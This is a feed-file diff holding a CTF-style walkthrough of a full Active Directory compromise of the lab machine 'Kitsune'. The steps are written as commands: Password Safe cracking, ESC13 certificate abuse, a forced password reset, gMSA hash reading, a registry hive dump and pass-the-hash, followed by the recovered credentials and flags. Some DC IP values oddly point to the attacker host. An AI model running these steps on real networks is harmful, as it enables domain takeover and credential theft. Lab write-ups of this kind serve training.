-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.200.124.206 -b &lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt; -- -Pn -sC -sV -A -oN nmap/init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT      STATE SERVICE       VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;53/tcp    open  domain        Simple DNS Plus
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;88/tcp    open  kerberos-sec  Microsoft Windows Kerberos
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;135/tcp   open  msrpc         Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;139/tcp   open  netbios-ssn   Microsoft Windows NetBIOS
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;389/tcp   open  ldap          Microsoft Active Directory LDAP
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;445/tcp   open  microsoft-ds  SMB
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;464/tcp   open  kpasswd5      Kerberos Password Service
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;593/tcp   open  ncacn_http    Microsoft Windows RPC over HTTP
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;636/tcp   open  ssl/ldap      Microsoft Active Directory LDAPS
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3268/tcp  open  ldap          Active Directory Global Catalog
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3269/tcp  open  ssl/ldap      Active Directory Global Catalog over SSL
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;3389/tcp  open  ms-wbt-server RDP
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;5985/tcp  open  http          Microsoft HTTPAPI 2.0
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;9389/tcp  open  mc-nmf        .NET Message Framing
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49664/tcp open  msrpc         Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49666/tcp open  msrpc         Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49672/tcp open  msrpc         Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49673/tcp open  msrpc         Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49674/tcp open  ncacn_http    Microsoft Windows RPC over HTTP
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49693/tcp open  msrpc         Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49731/tcp open  msrpc         Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49735/tcp open  msrpc         Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;49779/tcp open  msrpc         Microsoft Windows RPC
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Additional findings:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Kitsune machine (Easy Windows / Active Directory).</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>OS:</strong> Windows</li>
+<li><strong>Difficulty:</strong> <code>Easy</code></li>
+<li><strong>Attacker IP:</strong> <code>10.1.68.87</code></li>
+<li><strong>Target Machine:</strong> <code>10.200.124.206</code></li>
+</ul>
+<p>The objective was to perform an internal penetration test against the client&rsquo;s Domain Controller, identify vulnerabilities, and assess the potential for full Active Directory domain compromise.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.200.124.206 -b <span style="color:#ae81ff">500</span> -- -Pn -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT      STATE SERVICE       VERSION
+</span></span><span style="display:flex;"><span>53/tcp    open  domain        Simple DNS Plus
+</span></span><span style="display:flex;"><span>88/tcp    open  kerberos-sec  Microsoft Windows Kerberos
+</span></span><span style="display:flex;"><span>135/tcp   open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>139/tcp   open  netbios-ssn   Microsoft Windows NetBIOS
+</span></span><span style="display:flex;"><span>389/tcp   open  ldap          Microsoft Active Directory LDAP
+</span></span><span style="display:flex;"><span>445/tcp   open  microsoft-ds  SMB
+</span></span><span style="display:flex;"><span>464/tcp   open  kpasswd5      Kerberos Password Service
+</span></span><span style="display:flex;"><span>593/tcp   open  ncacn_http    Microsoft Windows RPC over HTTP
+</span></span><span style="display:flex;"><span>636/tcp   open  ssl/ldap      Microsoft Active Directory LDAPS
+</span></span><span style="display:flex;"><span>3268/tcp  open  ldap          Active Directory Global Catalog
+</span></span><span style="display:flex;"><span>3269/tcp  open  ssl/ldap      Active Directory Global Catalog over SSL
+</span></span><span style="display:flex;"><span>3389/tcp  open  ms-wbt-server RDP
+</span></span><span style="display:flex;"><span>5985/tcp  open  http          Microsoft HTTPAPI 2.0
+</span></span><span style="display:flex;"><span>9389/tcp  open  mc-nmf        .NET Message Framing
+</span></span><span style="display:flex;"><span>49664/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49666/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49672/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49673/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49674/tcp open  ncacn_http    Microsoft Windows RPC over HTTP
+</span></span><span style="display:flex;"><span>49693/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49731/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49735/tcp open  msrpc         Microsoft Windows RPC
+</span></span><span style="display:flex;"><span>49779/tcp open  msrpc         Microsoft Windows RPC
+</span></span></code></pre></div><p>Additional findings:</p>
+<ul>
+<li><strong>Hostname:</strong> <code>DC01</code></li>
+<li><strong>Domain:</strong> <code>kitsune.local</code></li>
+<li><strong>OS:</strong> Windows, build <code>26100</code></li>
+<li><strong>Certificate Authority:</strong> <code>kitsune-DC01-CA</code></li>
+<li><strong>SMB signing:</strong> Enabled and required</li>
+<li><strong>Clock skew:</strong> Approximately <code>-15</code> seconds</li>
+<li><strong>RDP:</strong> Port <code>3389</code> open</li>
+<li><strong>WinRM:</strong> Port <code>5985</code> open</li>
+</ul>
+<p>The scan identified a Windows Active Directory Domain Controller exposing the standard AD services: DNS, Kerberos, LDAP, SMB, RDP, and WinRM.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="smb">SMB</h3>
+<p>I first checked for null credentials, which failed. Guest access with an empty password worked.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.200.124.206 -u <span style="color:#e6db74">&#39;&#39;</span> -p <span style="color:#e6db74">&#39;&#39;</span> --shares
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb 10.200.124.206 -u <span style="color:#e6db74">&#39;guest&#39;</span> -p <span style="color:#e6db74">&#39;&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="Guest SMB shares" loading="lazy" src="/images/hsm/kitsune/01.png"></p>
+<p>I connected with Impacket using the guest account.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>smbclient.py <span style="color:#e6db74">&#39;kitsune.local/guest:@DC01.kitsune.local&#39;</span>
+</span></span></code></pre></div><p>Inside the <code>Files</code> share I found several PDF files and a <code>.psafe3</code> file, which is an encrypted database used by Password Safe.</p>
+<p><img alt="Password Safe database" loading="lazy" src="/images/hsm/kitsune/02.png"></p>
+<hr>
+<h3 id="password-safe-database">Password Safe Database</h3>
+<p>Running <code>exiftool</code> on the <code>.psafe3</code> file reported it as an MP3 file, which was strange.</p>
+<p><img alt="exiftool result" loading="lazy" src="/images/hsm/kitsune/03.png"></p>
+<p>The <code>file</code> command correctly identified it as a Password Safe database.</p>
+<p><img alt="file result" loading="lazy" src="/images/hsm/kitsune/04.png"></p>
+<p>I cracked its password with John the Ripper using rockyou.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>pwsafe2john.py logins.psafe3 &gt; psafe_hash
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>john psafe_hash --wordlist<span style="color:#f92672">=</span>/usr/share/seclists/Passwords/Leaked-Databases/rockyou.txt
+</span></span></code></pre></div><p>The password was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>hellokitty
+</span></span></code></pre></div><p><img alt="Password cracked" loading="lazy" src="/images/hsm/kitsune/05.png"></p>
+<p>The database contained SQL credentials for <code>root</code>, network credentials for <code>ranch</code>, and an admin login.</p>
+<p><img alt="Recovered credentials" loading="lazy" src="/images/hsm/kitsune/06.png"></p>
+<p>Checking the PDF files revealed employee names on a timesheet.</p>
+<p><img alt="Timesheet PDF" loading="lazy" src="/images/hsm/kitsune/07.png"></p>
+<hr>
+<h3 id="valid-domain-user">Valid Domain User</h3>
+<p>I tested the recovered <code>ranch</code> credentials against SMB and found read/write access on the <code>Files</code> share.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb DC01.kitsune.local -u ranch -p <span style="color:#e6db74">&#39;R@nch2026!&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="ranch shares" loading="lazy" src="/images/hsm/kitsune/08.png"></p>
+<p>With a valid domain account, I collected BloodHound data.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodhound-ce-python -u <span style="color:#e6db74">&#39;ranch&#39;</span> -p <span style="color:#e6db74">&#39;R@nch2026!&#39;</span> -d kitsune.local <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -dc DC01.kitsune.local -ns 10.1.68.87 -c all --zip
+</span></span></code></pre></div><p><img alt="BloodHound collection" loading="lazy" src="/images/hsm/kitsune/10.png"></p>
+<p>BloodHound showed that the Administrator account was a member of Domain Admins.</p>
+<p><img alt="Administrator in Domain Admins" loading="lazy" src="/images/hsm/kitsune/11.png"></p>
+<hr>
+<h3 id="ad-cs">AD CS</h3>
+<p>I checked certificate templates with Certipy.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy find -u <span style="color:#e6db74">&#39;ranch&#39;</span> -p <span style="color:#e6db74">&#39;R@nch2026!&#39;</span> -dc-ip 10.1.68.87 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -target DC01.kitsune.local -vulnerable -json -output ranch_vul
+</span></span></code></pre></div><p>The <code>Kitsune-User</code> template was vulnerable to <strong>ESC13</strong>.</p>
+<p><img alt="ESC13 template" loading="lazy" src="/images/hsm/kitsune/13.png"></p>
+<p>BloodHound also showed that:</p>
+<ul>
+<li><code>schlop</code> was a member of Remote Management Users</li>
+<li>The Help Desk group had <code>GenericAll</code> over <code>schlop</code></li>
+</ul>
+<p><img alt="Remote Management Users" loading="lazy" src="/images/hsm/kitsune/14.png"></p>
+<p><img alt="GenericAll" loading="lazy" src="/images/hsm/kitsune/15.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="ranch--schlop">ranch → schlop</h3>
+<p>I requested a certificate using the vulnerable template.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy req -u <span style="color:#e6db74">&#39;ranch@kitsune.local&#39;</span> -p <span style="color:#e6db74">&#39;R@nch2026!&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -dc-ip <span style="color:#e6db74">&#39;10.1.68.87&#39;</span> -target <span style="color:#e6db74">&#39;DC01.kitsune.local&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -ca <span style="color:#e6db74">&#39;kitsune-DC01-CA&#39;</span> -template <span style="color:#e6db74">&#39;Kitsune-User&#39;</span>
+</span></span></code></pre></div><p>The first request returned a private SSH key instead of the expected PFX, and there was no SSH service on the box. I increased the key size to <code>4096</code> and tried again.</p>
+<p><img alt="Unexpected SSH key" loading="lazy" src="/images/hsm/kitsune/16.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy req -u <span style="color:#e6db74">&#39;ranch@kitsune.local&#39;</span> -p <span style="color:#e6db74">&#39;R@nch2026!&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -dc-ip <span style="color:#e6db74">&#39;10.1.68.87&#39;</span> -target <span style="color:#e6db74">&#39;DC01.kitsune.local&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -ca <span style="color:#e6db74">&#39;kitsune-DC01-CA&#39;</span> -template <span style="color:#e6db74">&#39;Kitsune-User&#39;</span> -key-size <span style="color:#ae81ff">4096</span>
+</span></span></code></pre></div><p>This worked.</p>
+<p><img alt="Certificate requested" loading="lazy" src="/images/hsm/kitsune/17.png"></p>
+<p>I authenticated with the PFX and retrieved a ccache file.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>certipy auth -pfx <span style="color:#e6db74">&#39;ranch.pfx&#39;</span> -dc-ip <span style="color:#e6db74">&#39;10.1.68.87&#39;</span>
+</span></span></code></pre></div><p><img alt="Certificate authentication" loading="lazy" src="/images/hsm/kitsune/18.png"></p>
+<p>Using the ccache, I confirmed full write permissions over <code>schlop</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>export KRB5CCNAME<span style="color:#f92672">=</span>ranch.ccache
+</span></span><span style="display:flex;"><span>bloodyAD -d kitsune.local -u ranch --host DC01.kitsune.local -k get writable --right ALL --detail
+</span></span></code></pre></div><p><img alt="Writable objects" loading="lazy" src="/images/hsm/kitsune/19.png"></p>
+<p>I changed <code>schlop</code>&rsquo;s password with bloodyAD.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>bloodyAD --host DC01.kitsune.local -d kitsune.local -u <span style="color:#e6db74">&#39;ranch&#39;</span> -k <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  set password <span style="color:#e6db74">&#39;schlop&#39;</span> <span style="color:#e6db74">&#39;Password123!&#39;</span>
+</span></span></code></pre></div><p><img alt="Password changed" loading="lazy" src="/images/hsm/kitsune/20.png"></p>
+<p>I verified the new credentials.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb DC01.kitsune.local -u schlop -p <span style="color:#e6db74">&#39;Password123!&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="Verified credentials" loading="lazy" src="/images/hsm/kitsune/21.png"></p>
+<p>Since <code>schlop</code> was in Remote Management Users, I connected over WinRM.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py -i DC01.kitsune.local -u <span style="color:#e6db74">&#39;schlop&#39;</span> -p <span style="color:#e6db74">&#39;Password123!&#39;</span>
+</span></span></code></pre></div><p><img alt="WinRM as schlop" loading="lazy" src="/images/hsm/kitsune/22.png"></p>
+<hr>
+<h3 id="schlop--pebble">schlop → pebble</h3>
+<p>In the home directory I found <code>networkAuth.cred</code>, containing credentials for <code>pebble</code> protected with DPAPI.</p>
+<p><img alt="networkAuth.cred" loading="lazy" src="/images/hsm/kitsune/23.png"></p>
+<p>Because the file was created by the current user, PowerShell could decrypt it:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-powershell" data-lang="powershell"><span style="display:flex;"><span>$cred = Import-CliXml -Path <span style="color:#e6db74">&#34;networkAuth.cred&#34;</span>
+</span></span><span style="display:flex;"><span>$cred.UserName
+</span></span><span style="display:flex;"><span>$cred.GetNetworkCredential().Password
+</span></span></code></pre></div><p><img alt="Decrypted credentials" loading="lazy" src="/images/hsm/kitsune/24.png"></p>
+<p>The user flag was on the Desktop.</p>
+<p><img alt="User flag" loading="lazy" src="/images/hsm/kitsune/26.png"></p>
+<p>I verified the recovered credentials against SMB.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb DC01.kitsune.local -u <span style="color:#e6db74">&#39;pebble&#39;</span> -p <span style="color:#e6db74">&#39;PebbleIs47!&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="pebble credentials verified" loading="lazy" src="/images/hsm/kitsune/25.png"></p>
+<hr>
+<h3 id="pebble--svc_gmsa">pebble → svc_gmsa$</h3>
+<p>BloodHound showed that <code>pebble</code> was a member of Domain Users and IT.</p>
+<p><img alt="pebble groups" loading="lazy" src="/images/hsm/kitsune/27.png"></p>
+<p>The IT group had <code>ReadGMSAPassword</code> on <code>SVC_GMSA$</code>. That account had <code>SeBackupPrivilege</code> on the Domain Controller, which would allow dumping NTDS.dit and extracting all domain password hashes.</p>
+<p><img alt="ReadGMSAPassword" loading="lazy" src="/images/hsm/kitsune/28.png"></p>
+<p>I read the <code>svc_gmsa$</code> NTLM hash with NetExec:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc ldap DC01.kitsune.local -u <span style="color:#e6db74">&#39;pebble&#39;</span> -p <span style="color:#e6db74">&#39;PebbleIs47!&#39;</span> --gmsa
+</span></span></code></pre></div><p><img alt="GMSA hash" loading="lazy" src="/images/hsm/kitsune/29.png"></p>
+<p>The hash was:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>b8696283f6628ac0ccee1434a519ba06
+</span></span></code></pre></div><p>I authenticated as the GMSA account.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb DC01.kitsune.local -u <span style="color:#e6db74">&#39;svc_gmsa$&#39;</span> <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -H <span style="color:#e6db74">&#39;b8696283f6628ac0ccee1434a519ba06&#39;</span> --shares
+</span></span></code></pre></div><p><img alt="GMSA SMB authentication" loading="lazy" src="/images/hsm/kitsune/30.png"></p>
+<hr>
+<h3 id="domain-compromise">Domain Compromise</h3>
+<p>Because <code>SVC_GMSA$</code> was a member of Backup Operators, I could remotely back up the SAM and SYSTEM registry hives from the Domain Controller. Backup Operators do not have the replication rights required for DCSync, so credentials had to be extracted offline instead.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nxc smb DC01.kitsune.local -u svc_gmsa$ <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -H <span style="color:#e6db74">&#39;b8696283f6628ac0ccee1434a519ba06&#39;</span> -M backup_operator
+</span></span></code></pre></div><p><img alt="backup_operator" loading="lazy" src="/images/hsm/kitsune/31.png"></p>
+<p>This returned the Administrator hash:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>2dffec5d0dda0cbc8bf571471641e001
+</span></span></code></pre></div><p>I authenticated as Administrator over WinRM.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>evil-winrm-py -i DC01.kitsune.local -u Administrator -H <span style="color:#e6db74">&#39;2dffec5d0dda0cbc8bf571471641e001&#39;</span>
+</span></span></code></pre></div><p><img alt="Administrator shell" loading="lazy" src="/images/hsm/kitsune/32.png"></p>
+<p>The root flag was in <code>C:\Users\Administrator\Desktop</code>.</p>
+<p><img alt="Root flag" loading="lazy" src="/images/hsm/kitsune/33.png"></p>
+<hr>
+<h2 id="tools">Tools</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>pipx install git+https://github.com/Pennyw0rth/NetExec
+</span></span><span style="display:flex;"><span>pipx install impacket
+</span></span><span style="display:flex;"><span>pipx install bloodhound-ce
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>pipx install certipy-ad
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>pipx install evil-winrm-py
+</span></span></code></pre></div><hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>guest:(empty)
+</span></span><span style="display:flex;"><span>ranch:R@nch2026!
+</span></span><span style="display:flex;"><span>Password Safe:hellokitty
+</span></span><span style="display:flex;"><span>schlop:Password123!
+</span></span><span style="display:flex;"><span>pebble:PebbleIs47!
+</span></span><span style="display:flex;"><span>svc_gmsa$:b8696283f6628ac0ccee1434a519ba06
+</span></span><span style="display:flex;"><span>Administrator:2dffec5d0dda0cbc8bf571471641e001
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:HSM{823c2a4327e8b2e6bd762996115c071a}
+</span></span><span style="display:flex;"><span>root:HSM{13c4897877292fc104173ad41e4d166a}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Connection - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnyx/connection/</link>
       <pubDate>Tue, 03 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnyx/connection/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform&lt;/strong&gt;: &lt;code&gt;VulNyx&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty&lt;/strong&gt;: &lt;code&gt;Hard&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS&lt;/strong&gt;: &lt;code&gt;Windows&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.12&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify the LFI vulnerability, recover the Administrator&amp;rsquo;s credentials, and obtain Administrator access through WinRM.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;p&gt;I started with RustScan to identify exposed ports and running services.&lt;/p&gt;
